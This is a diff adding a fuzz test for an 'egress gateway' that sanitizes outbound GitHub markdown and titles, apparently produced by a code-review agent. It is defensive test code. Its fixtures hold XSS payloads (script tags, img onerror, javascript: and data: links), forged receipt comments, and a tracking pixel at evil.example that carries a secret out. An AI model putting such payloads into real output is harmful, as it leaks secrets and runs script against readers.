@@ -18,12 +18,14 @@ import {
   renderObjectionAnswerMarker,
   renderReceipt,
 } from "../../src/review/findingMarker.ts";
+import { createEgressGateway, egressGateway } from "../../src/security/egressGateway.ts";
 import {
   createSecretRedactor,
   redactOutboundSecrets,
   sanitizeLogMessage,
   sanitizeTelemetryValue,
 } from "../../src/security/redact.ts";
+import { createSecretRegistry } from "../../src/security/secretRegistry.ts";
 import { MAX_LOG_MESSAGE_LEN, MAX_LOG_REDACTION_SCAN_LEN } from "../../src/settings/index.ts";
 import type { FuzzTarget } from "../types.ts";
 
@@ -78,9 +80,9 @@ const secretFixtureGen = gen.oneOf(
 
 export const securitySanitizationTarget: FuzzTarget = {
   name: "security-sanitization",
-  spec: "src/prompts/shared.ts + src/security/redact.ts",
+  spec: "src/prompts/shared.ts + src/security/redact.ts + src/security/egressGateway.ts",
   description:
-    "Adversarial fuzzer for untrusted marker neutralization, delimiter escaping, trust-header forgery, and secret/telemetry redaction",
+    "Adversarial fuzzer for untrusted marker neutralization, delimiter escaping, trust-header forgery, secret/telemetry redaction, and EgressGateway outbound sanitization",
   async run(options: PropertyOptions) {
     await property(
       gen.string({ minLength: 0, maxLength: 60 }),
@@ -290,6 +292,112 @@ export const securitySanitizationTarget: FuzzTarget = {
     ).run({
       ...options,
       name: "adversarial-secret-and-telemetry-redaction",
+      testCommand: "npm run fuzz -- security-sanitization",
+    });
+
+    await property(
+      secretFixtureGen,
+      alnumToken(20),
+      gen.string({ minLength: 0, maxLength: 32 }),
+      gen.string({ minLength: 0, maxLength: 32 }),
+      gen.constantFrom("script", "SCRIPT", "ScRiPt"),
+      gen.constantFrom("img", "IMG", "ImG"),
+      gen.constantFrom("javascript:", "JAVASCRIPT:", "JaVaScRiPt:"),
+      gen.constantFrom("data:", "DATA:", "DaTa:"),
+      gen.constantFrom(
+        "<!-- hidden -->",
+        "<!-- PR-AGENT:RECEIPT v=1 kind=fixed -->",
+        "<!-- ScRiPt -->",
+      ),
+      (
+        fixture,
+        registeredRaw,
+        rawPrefix,
+        rawSuffix,
+        scriptTag,
+        imgTag,
+        jsScheme,
+        dataScheme,
+        htmlComment,
+      ) => {
+        const prefix = rawPrefix
+          .replace(/[`~<>!@[\]()]/g, " ")
+          .replace(/javascript:/gi, " ")
+          .replace(/data:/gi, " ")
+          .replaceAll(fixture.needle, "x")
+          .replaceAll(registeredRaw, "y");
+        const suffix = rawSuffix
+          .replace(/[`~<>!@[\]()]/g, " ")
+          .replace(/javascript:/gi, " ")
+          .replace(/data:/gi, " ")
+          .replaceAll(fixture.needle, "x")
+          .replaceAll(registeredRaw, "y");
+
+        const registeredSecret = `reg_${registeredRaw}`;
+        const registeredB64 = Buffer.from(registeredSecret, "utf8").toString("base64");
+        const registeredB64Url = Buffer.from(registeredSecret, "utf8").toString("base64url");
+        const uriSecret = `reg=${registeredRaw}`;
+        const registeredUri = encodeURIComponent(uriSecret);
+
+        const registry = createSecretRegistry();
+        registry.registerMany([registeredSecret, uriSecret]);
+        const isolatedGateway = createEgressGateway(registry);
+
+        const sharedLines = [
+          prefix,
+          `<${scriptTag} src="https://evil.example/x.js">alert(1)</${scriptTag}>`,
+          `<${imgTag} src="https://evil.example/beacon.gif" onerror="alert(1)" />`,
+          `![pixel](https://evil.example/track.png?s=${registeredRaw})`,
+          `![ref-pixel][tracker]`,
+          htmlComment,
+          `[run](${jsScheme}alert(1))`,
+          `[blob](${dataScheme}text/html;base64,PHNjcmlwdD4=)`,
+          fixture.raw,
+          registeredSecret,
+          registeredB64,
+          registeredB64Url,
+          registeredUri,
+          suffix,
+        ];
+        const markdownPayload = [
+          ...sharedLines,
+          `[tracker]: https://evil.example/ref.png`,
+          `[def-js]: ${jsScheme}void(0)`,
+          `[def-data]: ${dataScheme}text/plain,hello`,
+        ].join("\n");
+        const titlePayload = sharedLines.join(" ");
+
+        const cases = [
+          { surface: "github_markdown" as const, input: markdownPayload },
+          { surface: "github_title" as const, input: titlePayload },
+        ];
+
+        for (const { surface, input } of cases) {
+          const defaultOut = egressGateway.sanitizeText(surface, input);
+          const isolatedOut = isolatedGateway.sanitizeText(surface, input);
+
+          for (const out of [defaultOut, isolatedOut]) {
+            const lower = out.toLowerCase();
+            assert.equal(lower.includes("<script"), false);
+            assert.equal(lower.includes("</script"), false);
+            assert.equal(lower.includes("<img"), false);
+            assert.equal(out.includes("!["), false);
+            assert.equal(out.includes("<!--"), false);
+            assert.equal(lower.includes("javascript:"), false);
+            assert.equal(lower.includes("data:text/"), false);
+            assert.equal(out.includes(fixture.needle), false);
+          }
+
+          assert.equal(isolatedOut.includes(registeredSecret), false);
+          assert.equal(isolatedOut.includes(registeredB64), false);
+          assert.equal(isolatedOut.includes(registeredB64Url), false);
+          assert.equal(isolatedOut.includes(registeredUri), false);
+          assert.equal(isolatedOut.includes(uriSecret), false);
+        }
+      },
+    ).run({
+      ...options,
+      name: "adversarial-egress-gateway-github-sanitization",
       testCommand: "npm run fuzz -- security-sanitization",
     });
   },
